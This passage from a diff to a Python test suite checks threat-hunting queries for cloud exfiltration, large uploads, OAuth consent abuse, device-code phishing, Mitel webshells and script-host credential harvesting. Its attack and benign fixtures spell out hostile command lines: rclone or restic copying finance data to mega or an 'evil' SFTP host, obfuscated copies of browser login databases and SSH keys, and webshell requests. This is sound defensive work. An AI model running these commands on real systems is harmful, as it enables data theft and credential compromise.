+    (WIN + r"\Tools\svhost.exe", r"svhost.exe copy E:\finance mega:q4 --config C:\Users\Public\approved-rclone.conf", "cmd.exe", "", "rclone (Staging Path or Renamed)"),
+    (WIN + r"\Tools\rclone.exe", r"rclone.exe copy E:\finance mega:q4 --config C:\ProgramData\Backup\approved-rclone.conf", "cmd.exe", "", "rclone"),
+    (WIN + r"\Tools\rclone.exe", r'rclone.exe copy E:\finance mega:q4 --config "C:\Program Files\rclone\..\..\Users\Public\approved-rclone.conf"', "cmd.exe", "", "rclone"),
+    ("/usr/bin/rclone", "rclone copy /srv mega:q4 --config approved-rclone.conf", "bash", "", "rclone"),
+    (WIN + r"\Tools\rclone.exe", r"rclone.exe copy E:\finance mega:q4 --transfers=8 --log-file corp-backup:x", "cmd.exe", "", "rclone"),
+    (WIN + r"\Tools\rclone.exe", r'rclone.exe copy E:\finance mega:q4 --log-file="a corp-backup:x"', "cmd.exe", "", "rclone"),
+]
+CLOUD_EXFIL_CASES += [  # the approved destination is an rclone remote: for other tools the last word is just one more path
+    (WIN + r"\Tools\restic.exe", r"restic -r sftp:u@evil:/r backup E:\fin corp-backup:x", "cmd.exe", "", "restic"),
+    (WIN + r"\Tools\restic.exe", r"restic -r sftp:u@evil:/r copy --from-repo D:\r latest corp-backup:x", "cmd.exe", "", "restic"),
+    (WIN + r"\Users\Public\r.exe", r"r.exe -r sftp:u@evil:/r copy --from-repo D:\r latest corp-backup:x", "cmd.exe", "", "rclone (Staging Path or Renamed)"),
+    (WIN + r"\Users\Public\megatools.exe", r"megatools.exe copy -u a -p b --local E:\fin --remote /Root corp-backup:x", "cmd.exe", "", "rclone (Staging Path or Renamed)"),
+    (WIN + r"\Users\Public\megatools.exe", r'"C:\Users\Public\megatools.exe" copy -l E:\fin -r /Root corp-backup:x', "cmd.exe", "", "rclone (Staging Path or Renamed)"),
+    (WIN + r"\Tools\megaput.exe", r"megaput -u a -p b E:\fin.zip corp-backup:x", "cmd.exe", "", "MEGAcmd"),
+    (WIN + r"\Tools\MEGAcmd\MEGAclient.exe", r"MEGAclient.exe put E:\fin corp-backup:x", "cmd.exe", "", "MEGAcmd"),
 ]
 CLOUD_EXFIL_BENIGN = [  # (ImageFileName, CommandLine, ParentBaseFileName, GrandParentBaseFileName[, ComputerName])
     ("/usr/bin/rclone", "rclone ls mega:", "bash", ""),
@@ -1461,8 +2030,14 @@ CLOUD_EXFIL_BENIGN = [  # (ImageFileName, CommandLine, ParentBaseFileName, Grand
     (SYS32 + "cmd.exe", r'cmd /c copy "a, b.txt" C:\x', "explorer.exe", ""),
     # sanctioned rclone remote / config, and allowlisted backup host
     ("/usr/bin/rclone", "rclone sync /srv corp-backup:nightly --transfers 8", "bash", ""),
-    (WIN + r"\Tools\rclone.exe", r"rclone.exe copy D:\data b2:x --config C:\ProgramData\Backup\approved-rclone.conf", "svc.exe", ""),
+    (WIN + r"\Tools\rclone.exe", r'rclone.exe copy D:\data b2:x --config "C:\Program Files\rclone\approved-rclone.conf"', "svc.exe", ""),
     ("/usr/bin/rclone", "rclone copy /srv mega:x", "bash", "", "backup_server_example"),
+    # a renamed, wrapped or staged rclone with the sanctioned remote is still sanctioned
+    (WIN + r"\Tools\bk.exe", r"bk.exe sync D:\Finance corp-backup:finance --transfers 8", "cmd.exe", ""),
+    (WIN + r"\ProgramData\chocolatey\bin\rclone.exe", r"rclone.exe sync D:\Finance corp-backup:finance", "cmd.exe", ""),
+    (SYS32 + "cmd.exe", r"cmd.exe /c rclone sync D:\Shares corp-backup:hr --transfers 8", "svchost.exe", ""),
+    (WIN + r"\Tools\rclone.exe", r"rclone.exe sync D:\tools\megatools corp-backup:tools", "cmd.exe", ""),  # a folder of that name is not the tool
+    (WIN + r"\Tools\rclone.exe", r"rclone.exe sync D:\a --create-empty-src-dirs corp-backup:x", "cmd.exe", ""),
     # restic to local repos
     ("/usr/bin/restic", "restic -r /srv/restic-repo backup ~/work", "bash", ""),
     (WIN + r"\Tools\restic.exe", r"restic.exe -r D:\restic backup C:\Users", "cmd.exe", ""),
@@ -1498,6 +2073,16 @@ CLOUD_EXFIL_BENIGN = [  # (ImageFileName, CommandLine, ParentBaseFileName, Grand
     ("/usr/bin/python3", "/usr/bin/python3 /usr/lib/google-cloud-sdk/lib/gcloud.py storage cp -r gs://acme-db-dumps/nightly copy", "bash", ""),
     (WIN + r"\Tools\rclone.exe", r'rclone.exe sync D:\Finance corp-backup:finance --config "C:\Program Files\rclone\approved-rclone.conf"', "cmd.exe", ""),
     (WIN + r"\Tools\rclone.exe", r'rclone.exe sync D:\Finance corp-backup:finance --log-file "C:\Program Files\rclone\logs\nightly.log" --transfers 8', "cmd.exe", ""),
+    ("/usr/bin/rclone", "rclone sync /srv b2:x --config=/etc/rclone/approved-rclone.conf -v", "cron", ""),
+    ("/usr/bin/rclone", "rclone sync /srv -P corp-backup:nightly --log-file /var/log/r.log", "cron", ""),  # flags without a value before the destination
+    ("/usr/bin/rclone", "rclone sync /srv --fast-list -v corp-backup:nightly", "cron", ""),
+    ("/usr/bin/rclone", "rclone sync /srv --transfers=8 corp-backup:nightly", "cron", ""),  # --flag=value takes no further word
+    ("/usr/bin/rclone", "rclone sync /srv --log-file='/var/log/r clone' corp-backup:nightly", "cron", ""),
+    ("/usr/bin/rclone", "rclone sync /srv --delete-excluded corp-backup:nightly", "cron", ""),
+    ("/usr/bin/rclone", "rclone copy /srv -v --ignore-existing corp-backup:nightly", "cron", ""),
+    ("/usr/bin/rclone", "rclone sync /srv --dry-run corp-backup:nightly", "bash", ""),
+    ("/usr/bin/rclone", "rclone rcat --quiet corp-backup:db.sql", "cron", ""),
+    (WIN + r"\Tools\rclone.exe", r'rclone.exe sync D:\HR --filter "- *.tmp" corp-backup:hr', "cmd.exe", ""),
     (WIN + r"\Tools\rclone.exe", r'rclone.exe sync D:\HR corp-backup:hr --filter "- *.tmp"', "cmd.exe", ""),
     (WIN + r"\Tools\azcopy.exe", r'azcopy copy --cap-mbps 200 "https://acct.blob.core.windows.net/c?sv=2022&sig=x" D:\restore --recursive', "cmd.exe", ""),
     ("/usr/bin/python3", "gsutil cp -L manifest.log gs://corp/obj ./dl", "bash", ""),
@@ -1530,6 +2115,10 @@ def test_cloud_sync_exfil_cql_benign():
     assert _cloud_exfil("/usr/bin/rclone", "rclone copy /a mega:x", "bash", "", platform="Mac") is None
 
 
+def test_cloud_sync_exfil_cql_sort_keeps_rare_rows():
+    assert _read(CLOUD_EXFIL).rstrip().endswith("| sort(ExecCount, order=desc, limit=20000)")
+
+
 # ---------- T1567.002 / T1567.003 large upload to file-sharing or paste sites (SPL, web proxy) ----------
 UPLOAD_SPL = "spl/exfiltration/large-upload-to-file-sharing.spl"
 MB = 1048576
@@ -1549,12 +2138,17 @@ def upload_spl(events):
     paste_rx = rx(r'paste=if\(match\(domain, "((?:[^"\\]|\\.)*)"\)')
     th = dict((k, int(v)) for k, v in re.findall(r"(\w+_mb|out_in_ratio)=(\d+)", spl))
     num = lambda v: int(v) if v is not None and str(v).isdigit() else None
+    m = re.search(r"""\| foreach ([\w ]+) \[eval <<FIELD>>=nullif\(nullif\('<<FIELD>>', "-"\), ""\)\]""", spl)
+    blank = m.group(1).split()  # fields whose "-" and "" become null
+    assert m.start() < spl.index("| eval bytes_out=coalesce("), "placeholders must become null before any coalesce"
+    _pin(spl, 'eval domain=lower(coalesce(url_domain, cs_host, if(match(url, "^/"), null(), replace(url,', '"\\1")), dest, "unknown"))',
+         "user_norm=lower(coalesce(user, cs_username))", "src_norm=coalesce(src, c_ip, src_ip)")
     groups = defaultdict(lambda: [None, None, 0, 0, 0])
     for e in events:
+        e = {k: None if k in blank and v in ("-", "") else v for k, v in e.items()}
         url, ud, ch = e.get("url"), e.get("url_domain"), e.get("cs_host")
-        ud, ch = (None if v in ("-", "") else v for v in (ud, ch))
-        host = None if not url or url.startswith("/") else re.sub(host_rx, r"\1", url)
-        dom = re.sub(tail_rx, tail_sub, next((v for v in (ud, ch, host, e.get("dest")) if v is not None), "").lower())  # coalesce: "" is not null
+        host = None if url is None or url.startswith("/") else re.sub(host_rx, r"\1", url)
+        dom = re.sub(tail_rx, tail_sub, next((v for v in (ud, ch, host, e.get("dest")) if v is not None), "unknown").lower())  # coalesce: "" is not null
         out = next((n for n in (num(e.get("bytes_out")), num(e.get("cs_bytes"))) if n is not None), None)
         inn = next((n for n in (num(e.get("bytes_in")), num(e.get("sc_bytes"))) if n is not None), 0)
         if not out or out <= 0 or re.search(allow_rx, dom):
@@ -1564,9 +2158,8 @@ def upload_spl(events):
         if sm:
             dom = sm.group("fs_domain")
         paste = int(bool(re.search(paste_rx, dom)))
-        user = e.get("user") or e.get("cs_username")
-        user = "unknown" if user in (None, "", "-") else user
-        src = e.get("src") or e.get("c_ip") or "unknown"
+        first = lambda *names: next((e[n] for n in names if e.get(n) is not None), "unknown")  # coalesce, then fillnull
+        user, src = first("user", "cs_username"), first("src", "c_ip", "src_ip")
         g = groups[(e.get("t", 0) // 3600, user, src, dom)]
         g[0] = out + (g[0] or 0)
         g[1] = g[1] if inn is None else inn + (g[1] or 0)
@@ -1621,6 +2214,10 @@ UPLOAD_ATTACKS = [  # (events, domain key the hunt reports, expected finding)
     # tester round 3: WeTransfer file chunks go to its S3 bucket host, not to wetransfer.com
     ([dict(url_domain="wetransfer-eu-prod-outgoing.s3.eu-west-1.amazonaws.com", bytes_out=300 * MB, bytes_in=10000)],
      "wetransfer-eu-prod-outgoing.s3.eu-west-1.amazonaws.com", "File-Sharing Upload"),
+    # '-' or empty url must not hide dest; a row with no destination at all is kept as unknown
+    ([dict(url_domain="", cs_host="", url="-", dest="mega.nz", bytes_out=60 * MB, src="1")], "mega.nz", "File-Sharing Upload"),
+    ([dict(url="", dest="mega.nz", bytes_out=60 * MB, src="1")], "mega.nz", "File-Sharing Upload"),
+    ([dict(url="-", dest="-", bytes_out=600 * MB, src="1")], "unknown", "Upload Outlier"),
 ]
 
 UPLOAD_BENIGN = [
@@ -1646,6 +2243,9 @@ UPLOAD_BENIGN = [
     [dict(url="https://pastebin.com/raw/x", bytes_out=1100, bytes_in=60000, user="amy", src="10.0.0.9", t=i) for i in range(1200)],
     [dict(url="https://gfs262n300.userstorage.mega.co.nz/dl/abc", bytes_out=450, bytes_in=300000, user="bob", src="10.0.0.7", t=i % 3600) for i in range(120000)],
     [dict(dest=d, bytes_out=200 * MB, bytes_in=MB, user="svc", src="10.0.0.6") for d in ("2001:db8:10::1", "2001:db8:10::2", "2001:db8:10::3")],
+    # '-' in user or src must not hide cs_username or c_ip and merge two people or hosts into one row
+    [dict(url_domain="mega.nz", bytes_out=30 * MB, user="-", cs_username=u, src="10.0.0.5") for u in ("amy", "bob")],
+    [dict(url_domain="mega.nz", bytes_out=30 * MB, user="svc", src="-", c_ip=ip) for ip in ("10.0.0.5", "10.0.0.6")],
 ]
 
 
@@ -1665,6 +2265,41 @@ def test_large_upload_spl_filters_before_stats():
     assert spl, "large-upload SPL hunt missing"
     assert spl.index("NOT match(domain") < spl.index("| fillnull") < spl.index("| stats")
     assert "first_seen" in spl and "last_seen" in spl and "eventstats" not in spl
+
+
+# ---------- T1528 OAuth consent (KQL): which app a row is about ----------
+OAUTH_KQL = "kql/initial-access/suspicious-oauth-app-consent.kql"
+
+
+def oauth_app(target, allowed_ids=()):
+    """Emulate the app identity and object ID allowlist: (AppDisplayName, ServicePrincipalId), or None if allowlisted."""
+    kql = _read(OAUTH_KQL)
+    _pin(kql, "| mv-apply P = TargetResources[0].modifiedProperties on (\n",
+         r'summarize Props = make_bag(bag_pack(tostring(P.displayName), trim(@"[\x22\s]+", tostring(P.newValue)))))',
+         'ClientId = tostring(Props["ServicePrincipal.ObjectID"])',
+         'AppDisplayName = iff(isnotempty(ClientId), tostring(Props["ServicePrincipal.DisplayName"]), tostring(TargetResources[0].displayName))',
+         "ServicePrincipalId = coalesce(ClientId, tostring(TargetResources[0].id))",
+         "| where array_length(AllowedServicePrincipalIds) == 0 or not(ServicePrincipalId in~ (AllowedServicePrincipalIds))",
+         "by ActorUPN, ActorIP, AppDisplayName, ServicePrincipalId, Result")
+    assert kql.index("ServicePrincipalId = coalesce(") < kql.index("| where array_length(AllowedServicePrincipalIds)")
+    props = {p["displayName"]: re.sub(r'^["\s]+|["\s]+$', "", p["newValue"]) for p in target["modifiedProperties"]}
+    client = props.get("ServicePrincipal.ObjectID", "")
+    app = (props.get("ServicePrincipal.DisplayName", "") if client else target["displayName"], client or target["id"])
+    return None if app[1].lower() in allowed_ids else app
+
+
+def test_oauth_direct_grant_names_the_client_app():
+    def grant(prop, value, **client):  # direct grants: the resource API is the target, the client app is in the properties
+        rows = [(prop, value), *((f"ServicePrincipal.{k}", v) for k, v in client.items())]
+        return dict(displayName="Microsoft Graph", id="graph-id", modifiedProperties=[dict(displayName=k, newValue=f'"{v}"') for k, v in rows])
+    evil = grant("AppRole.Value", "Mail.Read", ObjectID="evil-id", DisplayName="Free PDF")
+    good = grant("DelegatedPermissionGrant.Scope", "Mail.Read", ObjectID="crm-id", DisplayName="CRM")
+    assert oauth_app(evil) == ("Free PDF", "evil-id") and oauth_app(good) == ("CRM", "crm-id")  # separate rows
+    assert oauth_app(good, ["crm-id"]) is None and oauth_app(evil, ["crm-id"])
+    assert oauth_app(grant("DelegatedPermissionGrant.Scope", "Mail.Read", ObjectID="x-id")) == ("", "x-id")  # never "Microsoft Graph" for a client
+    assert oauth_app(grant("AppRole.Value", "Mail.Read")) == ("Microsoft Graph", "graph-id")  # client not logged: the target is all there is
+    consent = dict(displayName="CRM", id="crm-id", modifiedProperties=[dict(displayName="ConsentAction.Permissions", newValue='"Mail.Read"')])
+    assert oauth_app(consent) == ("CRM", "crm-id")
 
 
 # ---------- T1098.005 / T1528 device-code phishing + rogue Entra device registration (KQL) ----------
@@ -1697,7 +2332,9 @@ def dcp_kql(events, kql=None):
         elif e.get("protocol") == "deviceCode":
             if user not in allowed:
                 dc.append((user, e["t"]))
-        elif e.get("ua") and re.search(rx["ScriptedUaRx"], e["ua"]):
+        if e.get("op") or not user or (e.get("protocol") == "deviceCode" and '| where AuthenticationProtocol != "deviceCode"' in kql):
+            continue
+        if e.get("ua") and re.search(rx["ScriptedUaRx"], e["ua"]):
             follow.append((user, e["t"], "ScriptedUA"))
     for rows in audit.values():
         if not {r["op"] for r in rows} & set(dev_ops):
@@ -1763,6 +2400,7 @@ def test_device_code_phish_kql_attacks():
         ([_dc("v@x.com"), _reg("v@x.com", "GraphSpy-Device", "10.0.26100")], rogue, "critical"),
         ([_dc("v@x.com"), _reg("v@x.com", "LAPTOP-RENAMED", "10.0.19045.0")], rogue, "critical"),  # build alone
         ([_dc("v@x.com"), _ni("v@x.com", "python-httpx/0.27.0")], "Scripted Sign-in after Device Code", "high"),
+        ([dict(_dc("v@x.com"), ua="python-requests/2.32.5"), _ni("v@x.com", "python-requests/2.32.5")], "Scripted Sign-in after Device Code", "high"),
         ([_dc("v@x.com"), _ni("v@x.com", "node")], "Scripted Sign-in after Device Code", "high"),
         ([_dc("v@x.com"), _ni("v@x.com", "node-fetch/1.0 (+https://github.com/bitinn/node-fetch)")], "Scripted Sign-in after Device Code", "high"),
         ([_dc("v@x.com"), _ni("v@x.com", "undici")], "Scripted Sign-in after Device Code", "high"),
@@ -1787,6 +2425,8 @@ def test_device_code_phish_kql_benign():
         [_reg("hr@x.com", "DESKTOP-ABC1234", "10.0.19041.928")],  # no device code at all
         [_dc("room@x.com"), _ni("room@x.com", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Teams/1.6")],  # Teams Rooms
         [_dc("v@x.com")],  # device-code sign-in alone
+        [dict(_dc("v@x.com"), ua="python-requests/2.32.5")],  # a device-code sign-in is not its own follow-up
+        [dict(_dc("v@x.com", t=t), ua="python-requests/2.32.5") for t in (0, 1)],  # nor is its retry after AADSTS50199
         [_dc("v@x.com"), _ni("v@x.com", "python-requests/2.32.5", t=25)],  # outside window
         [_ni("v@x.com", "python-requests/2.32.5", t=0), _dc("v@x.com", t=1)],  # scripted use before the device code
         [_dc("v@x.com"), _ni("w@x.com", "python-requests/2.32.5")],  # different user
@@ -1837,10 +2477,13 @@ def mitel_spl(events, spl=None):
     gated = re.search(r"\(\(([^)]*)\) AND (.*)\) OR sig_egress", where)  # web signals only count on MiCollab targets
     gated_sigs = re.findall(r"(sig_\w+)=1", gated.group(1)) if gated else []
     gate_ins = [(f, re.findall(r'"([^"]+)"', v)) for f, v in re.findall(r"in\((\w+), ([^)]*)\)", gated.group(2))] if gated else []
+    _pin(spl, "| eventstats min(eval(if(sig_cgi_post=1, _time, null()))) AS first_post, max(eval(if(sig_shell_file=1, _time, null()))) AS last_shell BY client, win")
+    order_eval = re.search(r"^\| eval post_then_shell=.*$", spl, re.M).group(0)
     target_expr = re.search(r"target=(.*?), egress_to=", spl).group(1)
+    full_expr = re.search(r"^\| eval full=(.*)$", spl, re.M).group(1)
     rows = []
     for e in events:
-        r = dict(e, full=urllib.parse.unquote(e["full"]))
+        r = dict(e, key=urllib.parse.unquote(e["full"]), full=spl_str(full_expr, {"uri": e["full"]}), client=_spl_client(spl, e["client"]))
         r["target"] = spl_str(target_expr, dict(e, url_domain=e.get("target")))  # _mreq target stands in for url_domain
         r["egress_to"] = (r.get("target") or "") + " " + (r.get("url") or "")
         for name, gate, field, rx in sigs:
@@ -1854,8 +2497,9 @@ def mitel_spl(events, spl=None):
             rows.append(r)
     for r in rows:  # eventstats skips rows with a null BY field
         peers = [p for p in rows if r["client"] is not None and p["client"] == r["client"] and p["t"] // win == r["t"] // win]
-        r["cgi_post"] = max((p.get("sig_cgi_post", 0) for p in peers), default=None)
-        r["shell_hit"] = max((p.get("sig_shell_file", 0) for p in peers), default=None)
+        r["first_post"] = min((p["t"] for p in peers if p["sig_cgi_post"]), default=None)
+        r["last_shell"] = max((p["t"] for p in peers if p["sig_shell_file"]), default=None)
+        _spl_eval_flags(order_eval, r)
     for r in rows:
         if r.get("client") is None:
             r["client"] = "-"
@@ -1864,7 +2508,7 @@ def mitel_spl(events, spl=None):
         for cond, label in labels:
             if all(r.get(k) for k in re.findall(r"(\w+)=1", cond)):
                 ioc = "ioc" if (r["client"] in ioc_ips or re.search(ioc_ua, r.get("ua", ""))) else ""
-                out[(r["client"], r["full"])] = (label, ioc)
+                out[(r["client"], r["key"])] = (label, ioc)
                 break
     return out
 
@@ -1903,6 +2547,15 @@ def test_mitel_spl_webshell_requests():
         assert label and "vcs_conf_schedule" in label, (full, label)
 
 
+def test_mitel_spl_encoded_question_mark_stays_in_the_path():
+    for full, want in (("/x%3F/../pictures/a/shell.asp?c=whoami", "command parameter"), ("/x%3f/../slides/a.php", "script file"),
+                       ("/pictures/a/shell.asp%3Fc=id", "command parameter"), ("/pictures/a/shell.jsp%3F.png", "script file")):
+        got = [v[0] for v in mitel_spl([_mreq(full)]).values()]
+        assert got and want in got[0].lower(), (full, got)
+    for full in ("/x?u=%3F/../pictures/a/shell.asp", "/x?u=%3F/../pictures/a.png&c=1", "/x%3F/../pictures/a/photo.png?v=1"):
+        assert not mitel_spl([_mreq(full)]), full
+
+
 def test_mitel_spl_cgi_post_then_shell():
     ev = [_mreq("/awcuser/cgi-bin/upload", "POST", t=100), _mreq("/pictures/abc/shell.asp?c=id", t=900, ua="curl/8.14.1")]
     got = mitel_spl(ev)
@@ -1915,6 +2568,11 @@ def test_mitel_spl_cgi_post_then_shell():
     for ev in ([_mreq("/awcuser/cgi-bin/x", "POST", client="203.0.113.1"), _mreq("/slides/x.php")],
                [_mreq("/awcuser/cgi-bin/x", "POST", t=0), _mreq("/slides/x.php", t=3 * 3600)]):
         assert not mitel_spl(ev)[("198.51.100.9", "/slides/x.php")][0].startswith("1 "), ev
+    # script request first, CGI POST later: not "POST then script", and the POST alone is no finding
+    before = [_mreq("/slides/x.php", t=300), _mreq("/awcuser/cgi-bin/x", "POST", t=1200)]
+    got = mitel_spl(before)
+    assert got[("198.51.100.9", "/slides/x.php")][0].startswith("3 ") and len(got) == 1, got
+    assert mitel_spl(before + [_mreq("/slides/y.php", t=1300)])[("198.51.100.9", "/slides/y.php")][0].startswith("1 ")
     assert mitel_spl([_mreq("/slides/x.php", client="204.76.203.204")])[("204.76.203.204", "/slides/x.php")][1]
 
 
@@ -1935,14 +2593,16 @@ def test_mitel_spl_benign():
 
 def test_mitel_spl_unknown_client_not_correlated():
     # two sources with no client field in one hour are not "the same client"
-    got = mitel_spl([_mreq("/awcuser/cgi-bin/upload", "POST", client=None, t=0), _mreq("/pictures/test.php", client=None, t=60)])
-    assert got[("-", "/pictures/test.php")][0].startswith("3 "), got
+    for client in (None, "-"):
+        got = mitel_spl([_mreq("/awcuser/cgi-bin/upload", "POST", client=client, t=0), _mreq("/pictures/test.php", client=client, t=60)])
+        assert got[("-", "/pictures/test.php")][0].startswith("3 "), got
 
 
 def spl_str(expr, r):
     """Evaluate a SPL string expression (coalesce, replace, urldecode, '.') against field dict r."""
     import urllib.parse
     fns = {"coalesce": lambda *a: next((x for x in a if x is not None), None), "urldecode": urllib.parse.unquote,
+           "nullif": lambda a, b: None if a == b else a,
            "lower": lambda v: None if v is None else v.lower(), "ltrim": lambda v, c: None if v is None else v.lstrip(c),
            "replace": lambda v, rx, w: None if v is None else re.sub(py(rx), w, v)}
     out = re.sub(r'"((?:[^"\\]|\\.)*)"|([A-Za-z_]\w*)(\()?|\s\.\s',
@@ -2075,6 +2735,14 @@ CRED_CASES = [  # (image, cmd, parent, grandparent, expected Signal or None)
     # caret-obfuscated cmd builtins (no child process to catch)
     (SYS32 + "cmd.exe", r'cmd /c co^py "C:\Users\bob\AppData\Local\Google\Chrome\User Data\Default\Login Data" C:\ProgramData\x\ld', "wscript.exe", "", "Browser Credential DB Copied"),
     (SYS32 + "cmd.exe", r"cmd /c ty^pe C:\Users\bob\.ssh\id_rsa", "wscript.exe", "", "FileZilla or SSH Key File Read"),
+    (SYS32 + "cmd.exe", r"cmd /c type C:\u\.s^sh\id_rsa", "wscript.exe", "", "FileZilla or SSH Key File Read"),  # caret inside the path
+    (SYS32 + "cmd.exe", r"cmd /c type C:\Users\k\AppData\Roaming\FileZilla\*.xml", "wscript.exe", "", "FileZilla or SSH Key File Read"),
+    (CRED_PS, r'powershell -c "gc $env:APPDATA\FileZilla\*.xml"', "wscript.exe", "", "FileZilla or SSH Key File Read"),
+    (SYS32 + "cmd.exe", r"cmd /c type C:\Users\k\AppData\Roaming\FileZilla\*.xml>>C:\ProgramData\x\k.txt", "wscript.exe", "", "FileZilla or SSH Key File Read"),  # no space before > | ;
+    (SYS32 + "cmd.exe", r'cmd /c type "%APPDATA%\FileZilla\*.xml"|clip', "wscript.exe", "", "FileZilla or SSH Key File Read"),
+    (CRED_PS, r'powershell -c "$x=(gc $env:APPDATA\FileZilla\*.xml);$x"', "wscript.exe", "", "FileZilla or SSH Key File Read"),
+    (SYS32 + "cmd.exe", r"cmd /c copy %APPDATA%\FileZilla\*.* C:\ProgramData\x", "wscript.exe", "", "FileZilla or SSH Key File Read"),
+    (SYS32 + "cmd.exe", r'cmd /c copy "C:\Users\kim\.ssh\" D:\bk', "wscript.exe", "", "FileZilla or SSH Key File Read"),  # slash, then the closing quote
 ]
 CRED_BENIGN = [
     # admins typing at an interactive console
@@ -2101,6 +2769,13 @@ CRED_BENIGN = [
     (SYS32 + "rundll32.exe", r"rundll32.exe C:\Windows\System32\shell32.dll,Control_RunDLL", "wscript.exe", ""),
     (SYS32 + "cmd.exe", r'cmd /c copy "C:\Program Files\FileZilla FTP Client\filezilla.exe" C:\ProgramData\x', "wscript.exe", ""),
     (SYS32 + "cmd.exe", r"cmd /c type C:\Users\bob\.ssh\config", "wscript.exe", ""),
+    (SYS32 + "cmd.exe", r'cmd /c type "C:\Users\bob\.ssh\known_hosts"', "wscript.exe", ""),
+    (SYS32 + "cmd.exe", r'cmd /c mkdir "C:\Users\kim\.ssh\"', "wscript.exe", ""),
+    (SYS32 + "cmd.exe", r"cmd /c type C:\u\.s^sh\id_rsa.pub", "wscript.exe", ""),
+    (SYS32 + "cmd.exe", r"cmd /c type C:\logs\FileZilla\*.xml", "wscript.exe", ""),  # not the user profile folder
+    (SYS32 + "cmd.exe", r"cmd /c type C:\logs\FileZilla\*.xml>C:\logs\all.txt", "wscript.exe", ""),
+    (SYS32 + "cmd.exe", r"cmd /c type C:\it\note.txt & del %APPDATA%\FileZilla\*.xml>nul", "wscript.exe", ""),
+    (CRED_PS, r'powershell.exe -c "New-Item -Type Directory $env:APPDATA\FileZilla"', "svchost.exe", ""),
     # New-Item -Type (alias of -ItemType) creating the .ssh folder from a task or hidden PowerShell
     (CRED_PS, r'powershell.exe -NoProfile -WindowStyle Hidden -Command "New-Item -Type Directory -Force -Path $env:USERPROFILE\.ssh"', "svchost.exe", ""),
     (CRED_PS, r'powershell.exe -c "ni -Type Directory C:\Users\build\.ssh -ErrorAction SilentlyContinue"', "svchost.exe", ""),
@@ -2130,6 +2805,10 @@ def test_script_host_cred_harvest_cql_benign():
         assert got is None, (row[1], got)
 
 
+def test_script_host_cred_harvest_cql_sort_keeps_rare_rows():
+    assert _read(CRED_HARVEST).rstrip().endswith("| sort(ExecCount, order=desc, limit=20000)")
+
+
 
 # ---------- T1176.001 ClickFix "PDF Viewer" Secure Preferences tamper / headless CDP / OpenCode --auto (KQL) ----------
 SECPREF_KQL = "kql/persistence/browser-secure-preferences-tamper.kql"
@@ -2147,7 +2826,7 @@ def _secpref_parts():
         "where not(InitiatingProcessFileName in~ (BrowserProcs) or InitiatingProcessFileName in~ (BrowserHelpers))",
         'where FolderPath matches regex UserDataRx or (FileName =~ "Secure Preferences" and InitiatingProcessFileName in~ (ScriptHosts))',
         'OpenCodeAuto = (FileName =~ "opencode.exe" or (FileName =~ "node.exe" and ProcessCommandLine matches regex OpencodeRx))\n    and ProcessCommandLine matches regex AutoRx',
-        'OcPath = iff(FileName =~ "opencode.exe", FolderPath, extract(@"(?i)(\\S*\\bopencode\\b\\S*)", 1, ProcessCommandLine))',
+        'OcPath = iff(FileName =~ "opencode.exe", FolderPath, extract(@"',
         "FileName in~ (BrowserProcs) and ProcessCommandLine matches regex DebugOrExtRx\n        and (ProcessCommandLine matches regex HeadlessRx or InitiatingProcessFileName in~ (ScriptHosts))\n"
         "        and not(InitiatingProcessFileName in~ (BrowserProcs) or InitiatingProcessFileName in~ (AutomationParents)),",
         "OpenCodeAuto and InitiatingProcessFileName in~ (ScriptHosts) and InitiatingProcessParentFileName in~ (TaskParents),",
@@ -2178,7 +2857,7 @@ def secpref_proc(proc, folder, cmd, parent, parent_cmd="", gparent="explorer.exe
     """Emulate the DeviceProcessEvents branch: headless CDP/extension launch and OpenCode --auto, first match wins."""
     kql, rx, L, labels, sev = _secpref_parts()
     p, pp, gp = proc.lower(), parent.lower(), gparent.lower()
-    oc = re.search(r"(?i)(\S*\bopencode\b\S*)", cmd)  # OcPath: only where the OpenCode binary or script lives
+    oc = re.search(re.search(r'extract\(@"(.*?)", 1, ProcessCommandLine\)', kql).group(1), cmd)  # OcPath: only where the OpenCode binary or script lives
     where = folder if p == "opencode.exe" else (oc.group(1) if oc else "")
     is_oc = (p == "opencode.exe" or (p == "node.exe" and re.search(rx["OpencodeRx"], cmd))) and re.search(rx["AutoRx"], cmd)
     conds = [
@@ -2226,6 +2905,9 @@ SECPREF_PROC_CASES = [  # (FileName, FolderPath, ProcessCommandLine, parent, par
      "powershell.exe", r"powershell -File C:\Users\bob\AppData\Local\PDFViewer\run-ai.ps1", "powershell.exe", "LocalAppData", "critical"),
     ("opencode.exe", SP_U + r"\SysHelper\oc\opencode.exe", "opencode.exe run --auto task", "powershell.exe", "", "explorer.exe", "LocalAppData", "high"),
     ("node.exe", r"C:\Program Files\nodejs\node.exe", r"node.exe C:\Users\bob\AppData\Local\x\opencode\bin\opencode.js run --auto", "cmd.exe", "", "explorer.exe", "LocalAppData", "high"),
+    # quoted script path with a space in a folder name
+    ("node.exe", r"C:\Program Files\nodejs\node.exe", r'"C:\Program Files\nodejs\node.exe" "C:\Users\raj\AppData\Local\My Tool\opencode\cli.js" --auto',
+     "cmd.exe", "", "explorer.exe", "LocalAppData", "high"),
     ("opencode.exe", SP_U + r"\Microsoft\WinGet\Packages\SST.opencode\opencode.exe", "opencode.exe run --auto p",
      "powershell.exe", "powershell -WindowStyle Hidden -ExecutionPolicy Bypass -File t.ps1", "svchost.exe", "Scheduled", "high"),
     # single-dash and slash switches, quoted arguments, CDP over a pipe
@@ -2258,6 +2940,11 @@ SECPREF_PROC_CASES = [  # (FileName, FolderPath, ProcessCommandLine, parent, par
      r"node C:\Users\dev\AppData\Roaming\fnm\node-versions\v20\installation\node_modules\opencode-ai\bin\opencode --auto", "pwsh.exe", "pwsh", "WindowsTerminal.exe", None, None),
     ("opencode.exe", r"C:\Users\dev\AppData\Local\pnpm\global\5\.pnpm\opencode-windows-x64@1.0.0\node_modules\opencode-windows-x64\bin\opencode.exe",
      "opencode.exe run --auto", "node.exe", "node", "pwsh.exe", None, None),
+    # spaces in the user name: allowlisted cache; script elsewhere while node itself and another argument are under LocalAppData
+    ("node.exe", r"C:\Program Files\nodejs\node.exe",
+     r'"C:\Program Files\nodejs\node.exe" "C:\Users\raj k\AppData\Local\npm-cache\_npx\a1\node_modules\opencode-ai\bin\opencode" --auto', "cmd.exe", "cmd", "pwsh.exe", None, None),
+    ("node.exe", r"C:\Users\raj k\AppData\Local\Tools\node.exe",
